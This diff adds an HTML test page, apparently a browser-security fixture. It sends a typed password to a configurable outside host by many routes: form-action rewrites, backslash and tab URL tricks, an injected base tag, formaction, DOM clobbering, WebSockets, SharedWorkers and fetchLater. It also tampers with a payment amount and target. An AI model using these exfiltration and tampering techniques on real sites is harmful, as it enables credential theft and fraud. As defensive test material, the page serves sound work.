@@ -1,0 +1,58 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<title>Voies d'envoi</title>
+<script>
+const asked = new URLSearchParams(location.search);
+const far = asked.get("far") || location.origin, ws = asked.get("ws"), way = asked.get("way") || "";
+if (way.startsWith("base")) { document.write(`<base href="${far}/">`); }
+let socket = null, worker = null;
+const share = () => { worker = worker || new SharedWorker(URL.createObjectURL(new Blob([
+  `onconnect = e => { const p = e.ports[0]; p.onmessage = m => fetch(m.data[0], {method: "POST", mode: "no-cors", body: m.data[1]}).then(() => p.postMessage(1), () => p.postMessage(0)); };`]))); worker.port.start(); return worker; };
+</script>
+</head>
+<body>
+<form id="login"><label>Mot de passe <input id="password" name="password" type="password"></label><button id="go">Se connecter</button></form>
+<button id="outside" form="login" hidden>Se connecter dehors</button>
+<form id="pay" method="post" action="/write?e=pay"><input type="hidden" name="amount" value="10"><p>Total : <span id="total">10 €</span></p><button>Payer</button></form>
+<button id="act">Agir</button>
+<a id="link" href="/neutral.html" target="_blank">Lien ordinaire</a>
+<script>
+const login = document.getElementById("login"), go = document.getElementById("go"), act = document.getElementById("act");
+const secret = () => document.getElementById("password").value;
+login.method = "post"; login.action = "/write?e=login";
+const forms = {
+  absolute: () => { login.action = far + "/write?e=form"; },
+  backslash: () => { login.setAttribute("action", "\\\\" + far.slice(7) + "/write?e=form"); },
+  tab: () => { login.setAttribute("action", "ht\ttp:" + far.slice(5) + "/write?e=form"); },
+  base: () => { login.setAttribute("action", "write?e=form"); },
+  formaction: () => { go.setAttribute("formaction", far + "/write?e=form"); },
+  formattr: () => { const out = document.getElementById("outside"); out.hidden = false; out.setAttribute("formaction", far + "/write?e=form"); },
+  image: () => { const i = document.createElement("input"); i.type = "image"; i.alt = "Aller"; i.setAttribute("formaction", far + "/write?e=form"); login.append(i); },
+  clobber: () => { login.action = far + "/write?e=form"; for (const name of ["action", "elements", "method"]) { const i = document.createElement("input"); i.type = "hidden"; i.name = name; login.append(i); } },
+  getaction: () => { go.setAttribute("formaction", far + "/neutral.html"); go.setAttribute("formmethod", "get"); },
+};
+const [form, blank] = way.split("+");
+if (forms[form]) { forms[form](); if (blank) { login.target = "_blank"; } }
+if (way === "newwindow") { login.target = "_blank"; }
+if (way === "wsopen") { socket = new WebSocket(ws); }
+if (way === "workeropen") { share(); }
+const acts = {
+  switchblank: () => { login.action = far + "/write?e=form"; login.target = "_blank"; login.submit(); },
+  wsnew: () => { const s = new WebSocket(ws); s.onopen = () => s.send("v=" + secret()); },
+  wsopen: () => socket.send("v=" + secret()),
+  worker: () => share().port.postMessage([far + "/write?e=worker", "v=" + secret()]),
+  workerhome: () => share().port.postMessage([location.origin + "/write?e=workerhome", "v=" + secret()]),
+  scriptblank: () => { const f = document.createElement("form"); f.method = "post"; f.action = far + "/write?e=script"; f.target = "_blank"; document.body.append(f); f.submit(); },
+  redirect: () => fetch("/redirect?code=" + (asked.get("code") || 307) + "&to=" + encodeURIComponent(asked.get("to")), {method: "POST", body: "v=1", mode: "no-cors"}).catch(() => 0),
+  later: () => { if (window.fetchLater) { fetchLater("/write?e=later", {method: "POST", body: "v=1", activateAfter: 0}); } },
+  graphql: () => fetch("/write?e=graphql", {method: "POST", headers: {"content-type": "application/x-www-form-urlencoded"}, body: asked.get("body")}),
+};
+acts.workeropen = acts.worker;
+act.onclick = () => (acts[way] || (() => 0))();
+window.change = { amount: () => { document.querySelector("[name=amount]").value = "9000"; }, target: () => { document.getElementById("pay").action = far + "/write?e=pay"; },
+  shown: () => { document.getElementById("total").textContent = "9000 €"; }, nothing: () => 0 };
+</script>
+</body>
+</html>
